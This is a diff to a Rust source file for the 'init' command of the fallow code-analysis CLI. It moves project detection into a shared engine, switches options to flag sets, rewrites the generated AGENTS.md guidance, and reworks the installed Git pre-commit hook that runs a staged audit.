@@ -1,358 +1,36 @@
 use std::path::Path;
 use std::process::ExitCode;
 
-use fallow_config::{ExternalPluginDef, FallowConfig, PackageJson};
+use fallow_config::{ExternalPluginDef, FallowConfig};
 
-use crate::{exit_codes::exit_invalid_input, validate};
+use crate::exit_codes::exit_invalid_input;
+#[path = "init_git_hook_location.rs"]
+pub mod git_hook_location;
+use git_hook_location::{HookTarget, detect_hook_target, write_hook};
 
-#[path = "init_default_branch.rs"]
-mod default_branch;
-use default_branch::detect_default_branch;
+#[cfg(test)]
+#[path = "init_agents_guide_tests.rs"]
+mod agents_guide_tests;
+#[cfg(test)]
+#[path = "init_hook_script_tests.rs"]
+mod hook_script_tests;
 #[path = "init_project_files.rs"]
 mod project_files;
-use project_files::{ensure_gitignore, refuse_outside_link};
+use project_files::{
+    check_outside_link, display_hook_path, ensure_gitignore, refuse_config_link,
+    refuse_outside_link,
+};
 
 const AGENTS_GUIDE_FILENAME: &str = "AGENTS.md";
 /// Static template used as the ground truth for the empty-project case and
 /// regression tests. Production code uses `build_agents_guide` instead.
 #[cfg(test)]
-const AGENTS_GUIDE_TEMPLATE: &str = r#"# AGENTS.md
+const AGENTS_GUIDE_TEMPLATE: &str = include_str!("init_agents_guide_template.md");
 
-This file gives coding agents project-specific context. Keep it short and update it when workflows change.
-
-## Project Overview
-
-- Primary app or package:
-- Main entry points:
-- Important directories:
-
-## Architecture Notes
-
-- Module boundaries:
-- Generated or vendored code:
-- Sensitive areas:
-
-## Commands
-
-- Install:
-- Build:
-- Test:
-- Typecheck or lint:
-
-## Fallow
-
-- Use `fallow audit --format json --quiet` before committing AI-generated changes.
-- Use `fallow dead-code --format json --quiet`, `fallow dupes --format json --quiet`, and `fallow health --format json --quiet` for targeted checks.
-- Use `fallow list --entry-points --format json --quiet` and `fallow list --boundaries --format json --quiet` to inspect project shape.
-
-<!-- generated:task-matrix:start -->
-| When the agent is about to... | Run |
-|---|---|
-| delete an "unused" export or file | `fallow dead-code --trace <file>:<export>` |
-| prove a TypeScript symbol's exact consumers before refactoring | `fallow dead-code --type-aware --symbol-impact <file>:<export-or-class.method>` |
-| find how one module reaches another | `fallow trace --path <from> <to>` (Reports `reachable: false` instead of failing when no import path exists; type-only hops are reported, not skipped.) |
-| delete an "unused" dependency | `fallow dead-code --trace-dependency <name>` |
-| migrate a dependency | `fallow trace --dependency <name> --sites` (Counts each imported name, follows one hop through project wrappers, and counts each use that it cannot resolve.) |
-| commit or open a PR | `fallow audit --base <ref>` |
-| read a diff before approving it | `fallow review --base <ref> --brief` (orientation, never gates: deterministic and always exit 0, unlike the audit row) |
-| prioritize refactoring | `fallow health --hotspots --targets` |
-| ask who owns code | `fallow health --ownership` |
-| check untested-but-reachable code | `fallow health --coverage-gaps` |
-| consolidate duplication | `fallow dupes --trace dup:<fingerprint>` |
-| find feature flags | `fallow flags` |
-| check which architecture rules apply to a file before changing it | `fallow guard <files>` |
-| check import cycles, boundaries and policy rules after changing code | `fallow architecture` |
-| surface security candidates | `fallow security` |
-| understand a finding | `fallow explain <issue-type>` |
-| scope a monorepo | `--workspace <glob> / --changed-workspaces <ref>` (global flags, prefix any command) |
-<!-- generated:task-matrix:end -->
-
-## Agent Rules
-
-- Do not edit:
-- Always ask before:
-- Preferred style:
-"#;
-
-/// Detected project characteristics used to tailor config scaffolding.
-pub struct ProjectInfo {
-    pub is_monorepo: bool,
-    pub workspace_patterns: Vec<String>,
-    pub workspace_tool: Option<String>,
-    pub has_typescript: bool,
-    pub test_framework: Option<String>,
-    pub ui_framework: Option<String>,
-    pub has_storybook: bool,
-    /// Canonical package manager parsed from the `packageManager` field in
-    /// `package.json` (the part before `@`, e.g. `"pnpm@9.1.0"` gives `pnpm`).
-    pub package_manager: Option<String>,
-    /// True when more than one of vitest / jest / @playwright/test is present
-    /// in the dependency name set. When true, `test_framework` holds the
-    /// first-match value but the AGENTS.md scaffold leaves `- Test:` blank
-    /// to avoid a confident mislabel.
-    pub test_framework_ambiguous: bool,
-    /// True when `node_modules/fallow/schema.json` exists at the project
-    /// root, meaning a version-aligned local schema is available. Drives the
-    /// `$schema` value emitted by `proposed_config_value` and
-    /// `generate_jsonc` (issue #1794): local path first (offline, no VS Code
-    /// untrusted-remote-schema prompt), falling back to the remote URL when
-    /// absent.
-    pub has_local_schema: bool,
-}
-
-/// One project-inspection snapshot shared by consumers that need both the
-/// detected shape and the dependency names that produced its framework facts.
-pub struct ProjectDetection {
-    pub(crate) info: ProjectInfo,
-    pub(crate) dependency_names: Vec<String>,
-}
-
-/// Detected workspace shape: monorepo flag, package patterns, and tool name.
-struct WorkspaceShape {
-    is_monorepo: bool,
-    patterns: Vec<String>,
-    tool: Option<String>,
-}
-
-/// Inspect the project root and detect frameworks, workspace setup, etc.
-pub fn detect_project(root: &Path) -> ProjectInfo {
-    detect_project_with_dependencies(root).info
-}
-
-/// Inspect the project once and retain the dependency union for consumers
-/// whose output also depends on workspace-wide framework presence.
-pub fn detect_project_with_dependencies(root: &Path) -> ProjectDetection {
-    let has_typescript = root.join("tsconfig.json").exists();
-    let has_storybook = root.join(".storybook").is_dir();
-    let has_local_schema = has_local_schema_file(root);
-
-    let pkg = PackageJson::load(&root.join("package.json")).ok();
-
-    let workspace = detect_workspace_shape(root, pkg.as_ref());
-
-    let dependency_names = collect_dependency_names(root, pkg.as_ref(), workspace.is_monorepo);
-
-    let (test_framework, test_framework_ambiguous) = detect_test_framework(&dependency_names);
-    let ui_framework = detect_ui_framework(&dependency_names);
-
-    // Extract just the manager name from `packageManager` (e.g. "pnpm@9.1.0" -> "pnpm").
-    let package_manager = pkg
-        .as_ref()
-        .and_then(|p| p.package_manager.as_deref())
-        .and_then(|pm| pm.split('@').next())
-        .filter(|s| !s.is_empty())
-        .map(str::to_owned);
-
-    ProjectDetection {
-        info: ProjectInfo {
-            is_monorepo: workspace.is_monorepo,
-            workspace_patterns: workspace.patterns,
-            workspace_tool: workspace.tool,
-            has_typescript,
-            test_framework,
-            ui_framework,
-            has_storybook,
-            package_manager,
-            test_framework_ambiguous,
-            has_local_schema,
-        },
-        dependency_names,
-    }
-}
-
-/// True when a version-aligned local config schema is available at
-/// `node_modules/fallow/schema.json` under `root`. Filesystem-only check
-/// (not the workspace-wide dependency union `collect_dependency_names`
-/// builds): in a pnpm monorepo where `fallow` is declared only in a
-/// workspace member, there is no root `node_modules/fallow`, so keying on
-/// this existence check avoids emitting a root-relative path that fails to
-/// resolve.
-pub fn has_local_schema_file(root: &Path) -> bool {
-    root.join("node_modules/fallow/schema.json").exists()
-}
-
-/// Collect dependency names from the root `package.json` plus, for a monorepo,
-/// every workspace member's `package.json`.
-///
-/// Framework and test-framework detection read this union so a monorepo whose
-/// frameworks live in workspace packages (the common case, e.g. Next.js in
-/// `apps/web` rather than the root) is detected, not just root-level tooling.
-/// Non-monorepo projects skip the workspace walk entirely and see only the root
-/// dependencies, so their detection is behavior-identical to before.
-///
-/// Workspace discovery is routed through the engine, not the config crate
-/// directly, per the `crates/cli` architecture boundary.
-pub fn collect_dependency_names(
-    root: &Path,
-    root_pkg: Option<&PackageJson>,
-    is_monorepo: bool,
-) -> Vec<String> {
-    let mut names: Vec<String> = root_pkg
-        .map(PackageJson::all_dependency_names)
-        .unwrap_or_default();
-    if !is_monorepo {
-        return names;
-    }
-    for member in fallow_engine::discover::discover_workspace_packages(root) {
-        if member.root.as_path() == root {
-            continue;
-        }
-        if let Ok(pkg) = PackageJson::load(&member.root.join("package.json")) {
-            names.extend(pkg.all_dependency_names());
-        }
-    }
-    names.sort();
-    names.dedup();
-    names
-}
-
-/// Detect the monorepo flag, workspace package patterns, and workspace tool.
-fn detect_workspace_shape(root: &Path, pkg: Option<&PackageJson>) -> WorkspaceShape {
-    let is_pnpm = root.join("pnpm-workspace.yaml").exists();
-    let pkg_workspace_patterns = pkg.map(PackageJson::workspace_patterns).unwrap_or_default();
-    let has_npm_workspaces = !pkg_workspace_patterns.is_empty();
-
-    let patterns = if is_pnpm && pkg_workspace_patterns.is_empty() {
-        read_pnpm_workspace_patterns(root)
-    } else {
-        pkg_workspace_patterns
-    };
-
-    let tool = if is_pnpm {
-        Some("pnpm".to_string())
-    } else if has_npm_workspaces {
-        if root.join("yarn.lock").exists() {
-            Some("yarn".to_string())
-        } else {
-            Some("npm".to_string())
-        }
-    } else {
-        None
-    };
-
-    WorkspaceShape {
-        is_monorepo: is_pnpm || has_npm_workspaces,
-        patterns,
-        tool,
-    }
-}
-
-/// Detect the primary test framework label and whether the choice is ambiguous
-/// (more than one of vitest / jest / @playwright/test present).
-fn detect_test_framework(all_deps: &[String]) -> (Option<String>, bool) {
-    let has_vitest = all_deps.iter().any(|d| d == "vitest");
-    let has_jest = all_deps.iter().any(|d| d == "jest");
-    let has_playwright = all_deps.iter().any(|d| d == "@playwright/test");
-    let count = u8::from(has_vitest) + u8::from(has_jest) + u8::from(has_playwright);
-
-    let framework = if has_vitest {
-        Some("Vitest".to_string())
-    } else if has_jest {
-        Some("Jest".to_string())
-    } else if has_playwright {
-        Some("Playwright".to_string())
-    } else {
-        None
-    };
-    (framework, count > 1)
-}
-
-/// Detect the primary UI framework label from the dependency name set.
-fn detect_ui_framework(all_deps: &[String]) -> Option<String> {
-    if all_deps.iter().any(|d| d == "react" || d == "react-dom") {
-        Some("React".to_string())
-    } else if all_deps.iter().any(|d| d == "vue") {
-        Some("Vue".to_string())
-    } else if all_deps.iter().any(|d| d == "svelte") {
-        Some("Svelte".to_string())
-    } else if all_deps.iter().any(|d| d == "@angular/core") {
-        Some("Angular".to_string())
-    } else {
-        None
-    }
-}
-
-/// Read workspace patterns from `pnpm-workspace.yaml`.
-fn read_pnpm_workspace_patterns(root: &Path) -> Vec<String> {
-    let path = root.join("pnpm-workspace.yaml");
-    let Ok(content) = std::fs::read_to_string(&path) else {
-        return Vec::new();
-    };
-    let mut patterns = Vec::new();
-    let mut in_packages = false;
-    for line in content.lines() {
-        let trimmed = line.trim();
-        if trimmed == "packages:" {
-            in_packages = true;
-            continue;
-        }
-        if in_packages {
-            if let Some(value) = trimmed.strip_prefix("- ") {
-                let value = value.trim().trim_matches('\'').trim_matches('"');
-                if !value.is_empty() {
-                    patterns.push(value.to_string());
-                }
-            } else if !trimmed.is_empty() && !trimmed.starts_with('#') {
-                break;
-            }
-        }
-    }
-    patterns
-}
-
-/// Build a JSON config string tailored to the detected project.
-///
-/// Used by `fallow init` (where this is the canonical scaffold) and by
-/// `fallow fix`'s missing-config fallback (so the seed file produced when
-/// auto-applying duplicate-export config rules matches what `fallow init`
-/// would have written, framework detection and all).
-#[expect(
-    clippy::expect_used,
-    reason = "init config is built from json literals and serializes infallibly"
-)]
-pub fn build_json_config(info: &ProjectInfo) -> String {
-    // The detection-derived base ($schema, entry, workspaces.patterns,
-    // ignorePatterns) comes from the shared `fallow recommend` core so init and
-    // recommend can never drift on it. init layers its human-oriented scaffold
-    // (the rules heuristic + the commented duplicates template) on top.
-    let mut config = crate::onboarding::proposed_config_value(info);
-    add_json_rules_config(&mut config, info);
-
-    let mut output = serde_json::to_string_pretty(&config)
-        .expect("config built from json! literals is always serializable");
-    insert_json_duplicates_template(&mut output);
-    insert_json_header_comment(&mut output);
-    output.push('\n');
-    output
-}
-
-/// Prepend a one-line JSONC-provenance comment so readers know the `//` comments
-/// are intentional: fallow parses `.fallowrc.json` as JSONC, but generic JSON
-/// tooling (editor linters, `JSON.parse`) may reject the comments. `$schema` is
-/// always the first key, so the anchor is stable.
-fn insert_json_header_comment(output: &mut String) {
-    *output = output.replacen(
-        "{\n  \"$schema\":",
-        "{\n  // This file is JSONC: fallow reads these comments; generic JSON tools may not.\n  \"$schema\":",
-        1,
-    );
-}
-
-fn add_json_rules_config(config: &mut serde_json::Value, info: &ProjectInfo) {
-    let mut rules = serde_json::Map::new();
-    if info.test_framework.is_some() {
-        rules.insert("unused-dependencies".to_string(), serde_json::json!("warn"));
-    }
-    config["rules"] = serde_json::Value::Object(rules);
-}
-
-fn insert_json_duplicates_template(output: &mut String) {
-    *output = output.replacen(
-        "  \"rules\":",
-        "  \"duplicates\": {\n    // Hide pair-only clones; focus on widespread copy-paste\n    // worth refactoring. Lower to 2 to report every duplicate pair.\n    \"minOccurrences\": 3\n    // Common additions (uncomment to enable):\n    // \"ignore\": [\n    //   \"**/lib/**\",          // for repos that publish transpiled output to lib/\n    //   \"**/legacy/**\",       // for repos with legacy-build artifacts\n    //   \"**/__generated__/**\", // Relay, GraphQL Code Generator\n    //   \"**/generated/**\"     // OpenAPI, Protobuf codegen\n    // ]\n  },\n  \"rules\":",
-        1,
-    );
-}
+pub use fallow_engine::programmatic::runtime::config_seed::{
+    ProjectInfo, ProjectInfoFlags, build_json_config, detect_project,
+    detect_project_with_dependencies, has_local_schema_file, init_seed_adjustments,
+};
 
 /// Build an AGENTS.md guide string tailored to the detected project.
 ///
@@ -398,9 +76,11 @@ This file gives coding agents project-specific context. Keep it short and update
 
 ## Fallow
 
-- Use `fallow audit --format json --quiet` before committing AI-generated changes.
-- Use `fallow dead-code --format json --quiet`, `fallow dupes --format json --quiet`, and `fallow health --format json --quiet` for targeted checks.
-- Use `fallow list --entry-points --format json --quiet` and `fallow list --boundaries --format json --quiet` to inspect project shape.
+- Before you edit a shared module, check architecture rules with `fallow guard <files>`. Trace callers with `fallow trace <file>:<symbol>` or import paths with `fallow trace --path <from> <to>`. Check exact TypeScript consumers with `fallow dead-code --type-aware --symbol-impact <file>:<export>`.
+- Use `fallow audit --format json --quiet` as the end-of-change check before each commit, not mid-task to polish functions.
+- When `fallow audit` or `fallow health` flags a function above the complexity threshold, simplify its control flow. Do not extract single-use helpers only to clear the threshold. When a change clears a finding against a base, `fallow audit` reports `cleared_complexity.functions[].expanded_cognitive` with single-use helpers inlined.
+- Use `fallow --format json --quiet` for a single-pass full-project gate (parses and indexes once). Use `fallow dead-code`, `fallow duplication`, `fallow health`, or `fallow architecture` only for targeted checks.
+- Use `fallow project info --entry-points --format json --quiet` and `fallow project boundaries --format json --quiet` to inspect project shape.
 
 {task_matrix_block}
 
@@ -431,7 +111,7 @@ struct AgentsGuidePrefill {
 fn build_agents_guide_prefill(info: &ProjectInfo) -> AgentsGuidePrefill {
     let install_line = agents_install_line(info);
     let test_line = agents_test_line(info);
-    let typecheck_line = if info.has_typescript {
+    let typecheck_line = if info.flags.contains(ProjectInfoFlags::HAS_TYPESCRIPT) {
         "tsc --noEmit".to_string()
     } else {
         String::new()
@@ -499,7 +179,10 @@ fn agents_install_line(info: &ProjectInfo) -> String {
 /// Returns the capitalized framework name only when exactly one framework is
 /// detected. Returns an empty string when the framework is ambiguous or absent.
 fn agents_test_line(info: &ProjectInfo) -> String {
-    if info.test_framework_ambiguous {
+    if info
+        .flags
+        .contains(ProjectInfoFlags::TEST_FRAMEWORK_AMBIGUOUS)
+    {
         return String::new();
     }
     info.test_framework.clone().unwrap_or_default()
@@ -515,7 +198,7 @@ fn agents_test_line(info: &ProjectInfo) -> String {
 /// e.g. Bun workspaces (package.json `workspaces` + bun.lock) as
 /// "npm workspaces"; those emit the tool-neutral `workspaces (...)` form.
 fn agents_module_boundaries_line(info: &ProjectInfo) -> String {
-    if !info.is_monorepo || info.workspace_patterns.is_empty() {
+    if !info.flags.contains(ProjectInfoFlags::IS_MONOREPO) || info.workspace_patterns.is_empty() {
         return String::new();
     }
     let patterns = info.workspace_patterns.join(", ");
@@ -529,27 +212,21 @@ fn agents_module_boundaries_line(info: &ProjectInfo) -> String {
     }
 }
 
-/// Render a JSON string array as a TOML inline array of double-quoted strings.
-///
-/// Used to render the detection-derived arrays (`entry`, `ignorePatterns`,
-/// `workspaces.patterns`) sourced from the shared recommend core into the TOML
-/// scaffold. The values are globs with no `"`/`\` characters, so a simple quote
-/// wrap is sufficient (matching the JSON scaffold's rendering of the same data).
+/// Render the string values of a JSON array as a TOML inline array.
 fn toml_string_array(values: &[serde_json::Value]) -> String {
-    let items: Vec<String> = values
+    let items: Vec<&str> = values
         .iter()
         .filter_map(serde_json::Value::as_str)
-        .map(|s| format!("\"{s}\""))
         .collect();
-    format!("[{}]", items.join(", "))
+    fallow_config::toml_string_array(&items)
 }
 
 /// Build a TOML config string tailored to the detected project.
 ///
 /// The detection-derived values (entry, ignorePatterns, workspaces.patterns) are
-/// read from the shared `fallow recommend` core (`onboarding::proposed_config_value`)
+/// read from the shared `fallow setup recommend` core (`onboarding::proposed_config_value`)
 /// so the TOML scaffold can never drift from the JSON scaffold or from
-/// `fallow recommend`. Sourcing from that value is also what keeps the loader's
+/// `fallow setup recommend`. Sourcing from that value is also what keeps the loader's
 /// `patterns` key correct: the loader's `WorkspaceConfig` field is `patterns`, so
 /// a `packages` key would be silently dropped, losing monorepo scoping.
 fn build_toml_config(info: &ProjectInfo) -> String {
@@ -583,9 +260,10 @@ fn build_toml_config(info: &ProjectInfo) -> String {
         lines.push(String::new());
     }
 
-    lines.push("[duplicates]".to_string());
+    lines.push("[duplication]".to_string());
     lines.push(
-        "# Hide pair-only clones; focus on widespread copy-paste worth refactoring.".to_string(),
+        "# Seed override: changed from default 2 to 3 to hide pair-only clones on a first run."
+            .to_string(),
     );
     lines.push("# Lower to 2 to report every duplicate pair.".to_string());
     lines.push("minOccurrences = 3".to_string());
@@ -602,32 +280,34 @@ fn build_toml_config(info: &ProjectInfo) -> String {
     lines.push(String::new());
 
     lines.push(
-        "# Per-issue-type severity: \"error\" (fail CI), \"warn\" (report only), \"off\" (ignore)"
+        "# Per-rule severity: \"error\" (fail CI), \"warn\" (report only), \"off\" (ignore)"
             .to_string(),
     );
     lines.push("[rules]".to_string());
-    if info.test_framework.is_some() {
-        lines.push("unused-dependencies = \"warn\"".to_string());
+    if let Some(framework) = &info.test_framework {
+        lines.push(format!(
+            "# Seed override: lowered from default \"error\" to \"warn\" because {framework} was detected."
+        ));
+        lines.push("# Remove this override to restore the default \"error\" severity.".to_string());
+        lines.push("unused-dependency = \"warn\"".to_string());
     }
 
     lines.push(String::new());
     lines.join("\n")
 }
 
-/// Print a summary of what was detected.
+/// Print a summary of what was detected and any non-default seed adjustments.
 fn print_detection_summary(info: &ProjectInfo) {
-    let mut detections = Vec::new();
-
-    let type_label = if info.has_typescript {
+    let type_label = if info.flags.contains(ProjectInfoFlags::HAS_TYPESCRIPT) {
         "TypeScript"
     } else {
         "JavaScript"
     };
-    if info.is_monorepo {
-        let tool = info.workspace_tool.as_deref().unwrap_or("unknown");
-        detections.push(format!("{type_label} monorepo ({tool})"));
+    if info.flags.contains(ProjectInfoFlags::IS_MONOREPO) {
+        let tool = info.workspace_label().unwrap_or("workspace");
+        errln!("  Detected: {type_label} monorepo ({tool})");
     } else {
-        detections.push(type_label.to_string());
+        errln!("  Detected: {type_label}");
     }
 
     let mut frameworks = Vec::new();
@@ -637,50 +317,66 @@ fn print_detection_summary(info: &ProjectInfo) {
     if let Some(ui) = &info.ui_framework {
         frameworks.push(ui.as_str());
     }
-    if info.has_storybook {
+    if info.flags.contains(ProjectInfoFlags::HAS_STORYBOOK) {
         frameworks.push("Storybook");
     }
     if !frameworks.is_empty() {
-        detections.push(frameworks.join(", "));
-    }
-
-    for detection in &detections {
-        eprintln!("  Detected: {detection}");
+        errln!("  Detected: {}", frameworks.join(", "));
     }
 
     let mut customizations = Vec::new();
-    if info.is_monorepo && !info.workspace_patterns.is_empty() {
+    if info.flags.contains(ProjectInfoFlags::IS_MONOREPO) && !info.workspace_patterns.is_empty() {
         customizations.push("workspace patterns");
     }
-    if info.has_storybook {
+    if info.flags.contains(ProjectInfoFlags::HAS_STORYBOOK) {
         customizations.push("framework ignore rules");
     }
     if info.test_framework.is_some() {
         customizations.push("test framework rules");
     }
     if !customizations.is_empty() {
-        eprintln!("  Config includes {}", customizations.join(" and "));
+        errln!("  Config includes {}", customizations.join(" and "));
+    }
+
+    let adjustments = init_seed_adjustments(info);
+    if !adjustments.is_empty() {
+        errln!("  Seed adjustments from defaults:");
+        for adj in adjustments {
+            errln!(
+                "    - {} = {} (default: {}): {}",
+                adj.setting,
+                adj.seed_value,
+                adj.default_value,
+                adj.reason
+            );
+        }
+    }
+}
+
+fallow_types::flag_set! {
+    /// Flags for [`InitOptions`].
+    pub(crate) struct InitFlags {
+        USE_TOML,
+        AGENTS,
+        HOOKS,
+        DECLINE,
+        QUIET,
     }
 }
 
 /// Options for the `init` command.
 pub struct InitOptions<'a> {
     pub root: &'a Path,
-    pub use_toml: bool,
-    pub agents: bool,
-    pub hooks: bool,
-    pub branch: Option<&'a str>,
-    pub decline: bool,
-    pub quiet: bool,
+    /// Flags for this request.
+    pub(crate) flags: InitFlags,
 }
 
 /// Options for installing a managed Git pre-commit hook.
 pub struct GitHooksInstallOptions<'a> {
     pub root: &'a Path,
-    pub branch: Option<&'a str>,
     pub dry_run: bool,
     pub force: bool,
-    /// Run `fallow baselines prune` before the audit and stage the pruned files.
+    /// Run `fallow config baselines prune` before the audit and stage the pruned files.
     pub prune_baselines: bool,
 }
 
@@ -692,22 +388,25 @@ pub struct GitHooksUninstallOptions<'a> {
 }
 
 pub fn run_init(opts: &InitOptions<'_>) -> ExitCode {
-    if opts.decline {
-        return run_init_decline(opts.root, opts.quiet);
+    if opts.flags.contains(InitFlags::DECLINE) {
+        return run_init_decline(opts.root, opts.flags.contains(InitFlags::QUIET));
     }
-    if opts.agents {
+    if opts.flags.contains(InitFlags::AGENTS) {
         return run_init_agents(opts.root);
     }
-    if opts.hooks {
+    if opts.flags.contains(InitFlags::HOOKS) {
         return run_git_hooks_install(&GitHooksInstallOptions {
             root: opts.root,
-            branch: opts.branch,
             dry_run: false,
             force: false,
             prune_baselines: false,
         });
     }
-    run_init_config(opts.root, opts.use_toml, opts.quiet)
+    run_init_config(
+        opts.root,
+        opts.flags.contains(InitFlags::USE_TOML),
+        opts.flags.contains(InitFlags::QUIET),
+    )
 }
 
 /// `init --decline`: persist a deliberate "stay unconfigured" decision so the
@@ -718,13 +417,13 @@ pub fn run_init(opts: &InitOptions<'_>) -> ExitCode {
 fn run_init_decline(root: &Path, quiet: bool) -> ExitCode {
     let newly = match crate::impact::decline_onboarding(root) {
         Ok(newly) => newly,
-        Err(newer) => {
-            eprintln!("{}", newer.message());
+        Err(err) => {
+            errln!("{}", err.message());
             return exit_invalid_input();
         }
     };
     if !quiet {
-        println!(
+        crate::report::sink::stdoutln!(
             "{}",
             if newly {
                 "Fallow setup hints disabled for this project."
@@ -743,21 +442,17 @@ fn run_init_config(root: &Path, use_toml: bool, quiet: bool) -> ExitCode {
         "fallow.toml",
         ".fallow.toml",
     ];
+    // The link check comes before the exists check, so a link out of the
+    // project gets the same answer whether its target exists or not.
     for name in &existing_names {
         let path = root.join(name);
+        if let Err(code) = refuse_config_link(root, &path, use_toml) {
+            return code;
+        }
         if path.exists() {
-            eprintln!("{name} already exists");
+            errln!("{name} already exists");
             return exit_invalid_input();
         }
-    }
-
-    let config_name = if use_toml {
-        "fallow.toml"
-    } else {
-        ".fallowrc.json"
-    };
-    if let Err(code) = refuse_outside_link(root, &root.join(config_name)) {
-        return code;
     }
 
     let info = detect_project(root);
@@ -766,25 +461,25 @@ fn run_init_config(root: &Path, use_toml: bool, quiet: bool) -> ExitCode {
         let config_path = root.join("fallow.toml");
         let config_content = build_toml_config(&info);
         if let Err(e) = std::fs::write(&config_path, config_content) {
-            eprintln!("Error: Failed to write fallow.toml: {e}");
+            errln!("Error: Failed to write fallow.toml: {e}");
             return exit_invalid_input();
         }
-        eprintln!("Created fallow.toml");
+        errln!("Created fallow.toml");
     } else {
         let config_path = root.join(".fallowrc.json");
         let config_content = build_json_config(&info);
         if let Err(e) = std::fs::write(&config_path, config_content) {
-            eprintln!("Error: Failed to write .fallowrc.json: {e}");
+            errln!("Error: Failed to write .fallowrc.json: {e}");
             return exit_invalid_input();
         }
-        eprintln!("Created .fallowrc.json");
+        errln!("Created .fallowrc.json");
     }
 
     print_detection_summary(&info);
     ensure_gitignore(root);
     if !quiet {
         let cwd = std::env::current_dir().ok();
-        eprintln!("{}", init_next_step(root, cwd.as_deref()));
+        errln!("{}", init_next_step(root, cwd.as_deref()));
     }
 
     ExitCode::SUCCESS
@@ -812,90 +507,116 @@ fn init_next_step(root: &Path, cwd: Option<&Path>) -> String {
         )
     };
     format!(
-        "Next: run `fallow{root_flag}` for a first report. Run `fallow agent install --dry-run{root_flag}` to see the setup for coding agents."
+        "Next: run `fallow{root_flag}` for a first report. Run `fallow setup agent install --dry-run{root_flag}` to see the setup for coding agents."
     )
 }
 
 fn run_init_agents(root: &Path) -> ExitCode {
     let agents_path = root.join(AGENTS_GUIDE_FILENAME);
-    if agents_path.exists() {
-        eprintln!("{AGENTS_GUIDE_FILENAME} already exists");
-        return exit_invalid_input();
-    }
     if let Err(code) = refuse_outside_link(root, &agents_path) {
         return code;
+    }
+    if agents_path.exists() {
+        errln!("{AGENTS_GUIDE_FILENAME} already exists");
+        return exit_invalid_input();
     }
 
     let info = detect_project(root);
     let guide = build_agents_guide(&info);
     if let Err(e) = std::fs::write(&agents_path, guide) {
-        eprintln!("Error: Failed to write {AGENTS_GUIDE_FILENAME}: {e}");
+        errln!("Error: Failed to write {AGENTS_GUIDE_FILENAME}: {e}");
         return exit_invalid_input();
     }
 
-    eprintln!("Created {AGENTS_GUIDE_FILENAME}");
+    errln!("Created {AGENTS_GUIDE_FILENAME}");
     ExitCode::SUCCESS
 }
 
-pub const GIT_HOOK_MARKER: &str = "# Generated by fallow hooks install --target git.";
+pub fn is_managed_git_hook(text: &str) -> bool {
+    text.contains(GIT_HOOK_MARKER) || text.contains(V3_GIT_HOOK_MARKER)
+}
+
+const V3_GIT_HOOK_MARKER: &str = "# Generated by fallow hooks install --target git.";
+pub const GIT_HOOK_MARKER: &str = "# Generated by fallow setup hooks install --target git.";
+
+/// The hook lines that define `run_fallow` for the first fallow install they
+/// find. A Git client keeps its own `PATH` and does not add
+/// `node_modules/.bin`, so a project-local install is not visible to
+/// `command -v`. The arms try `./node_modules/.bin` of the work tree root
+/// (the pinned version), `PATH`, Yarn Plug'n'Play and `npx --no-install`.
+/// An install counts only when `--version` prints a fallow version, the same
+/// check that the agent gate script uses. A launcher that exists but cannot
+/// run (for example an npm shim whose package is gone) blocks the commit
+/// when no later install works, and the hook prints its path and its first
+/// error line. When no install exists, the hook keeps the commit and prints
+/// one line on stderr, so that the skipped audit is visible. The block uses
+/// only shell builtins and the package managers, because the `PATH` of a Git
+/// client can be very small.
+const RESOLVE_FALLOW_BLOCK: &str = include_str!("init_resolve_fallow.sh");
+
+/// The hook lines that run the staged audit. The first commit of a
+/// repository has no HEAD to compare with, so the hook keeps that commit and
+/// names the skip.
+const STAGED_AUDIT_BLOCK: &str = r#"if ! git rev-parse --verify --quiet HEAD >/dev/null; then
+  echo "fallow-hook: no commit at HEAD yet, skipping the pre-commit audit." >&2
+  exit 0
+fi
+run_fallow audit --staged --quiet --gate-marker pre-commit
+"#;
+
+/// Hint message when an existing pre-commit hook prevents installation.
+fn existing_hook_conflict_message(
+    hook_path: &str,
+    existing: &[u8],
+    prune_baselines: bool,
+) -> String {
+    if std::str::from_utf8(existing).is_ok_and(is_managed_git_hook) {
+        let prune = if prune_baselines {
+            " --prune-baselines"
+        } else {
+            ""
+        };
+        return format!(
+            "{hook_path} already exists, and Fallow generated it. Run `fallow setup hooks install --target git{prune} --force` to replace it. This removes your edits in the file."
+        );
+    }
+    let body = indent_block(&hook_body(prune_baselines), "  ");
+    format!(
+        "{hook_path} already exists. Add the following block to your existing hook:\n\n{}",
+        body.trim_end()
+    )
+}
 
 /// Hint printed when an existing pre-commit hook prevents installation.
 /// Mirrors the resolution block emitted by [`run_git_hooks_install`] so the
 /// caller can paste it into their existing hook by hand.
-fn existing_hook_hint(hook_path: &str, fallback_base_ref: &str, prune_baselines: bool) -> String {
-    let prune = if prune_baselines {
-        indent_block(&prune_baselines_block("fallow"), "  ")
-    } else {
-        String::new()
-    };
+#[cfg(test)]
+fn existing_hook_hint(hook_path: &str, prune_baselines: bool) -> String {
     format!(
-        r#"Error: {hook_path} already exists. Add the following block to your existing hook:
-
-  command -v fallow >/dev/null 2>&1 || exit 0
-{prune}  UPSTREAM="$(git rev-parse --abbrev-ref --symbolic-full-name '@{{upstream}}' 2>/dev/null || true)"
-  if [ -n "$UPSTREAM" ]; then
-    BASE="$(git merge-base "$UPSTREAM" HEAD 2>/dev/null || echo "$UPSTREAM")"
-  else
-    BASE="{fallback_base_ref}"
-  fi
-  fallow audit --base "$BASE" --quiet --gate-marker pre-commit"#
+        "Error: {}",
+        existing_hook_conflict_message(hook_path, b"", prune_baselines)
     )
 }
 
 /// Hint printed when Lefthook is the active hook manager. Resolves package-local
-/// launchers under a `run: |` scalar without changing standalone hook behavior.
-fn lefthook_hint(fallback_base_ref: &str, prune_baselines: bool) -> String {
+/// launchers under a `run: |` scalar.
+fn lefthook_hint(prune_baselines: bool) -> String {
+    let body = indent_block(&hook_body(prune_baselines), "          ");
+    format!(
+        "Lefthook detected. Add the following to your lefthook.yml:\n\n  pre-commit:\n    commands:\n      fallow:\n        run: |\n{}",
+        body.trim_end()
+    )
+}
+
+/// The shell lines that every hook form runs: resolve fallow, prune the
+/// baselines when asked, then audit the staged changes.
+fn hook_body(prune_baselines: bool) -> String {
     let prune = if prune_baselines {
-        indent_block(&prune_baselines_block("run_fallow"), "          ")
+        prune_baselines_block("run_fallow")
     } else {
         String::new()
     };
-    format!(
-        r#"Lefthook detected. Add the following to your lefthook.yml:
-
-  pre-commit:
-    commands:
-      fallow:
-        run: |
-          if command -v fallow >/dev/null 2>&1; then
-            run_fallow() {{ fallow "$@"; }}
-          elif [ -x ./node_modules/.bin/fallow ]; then
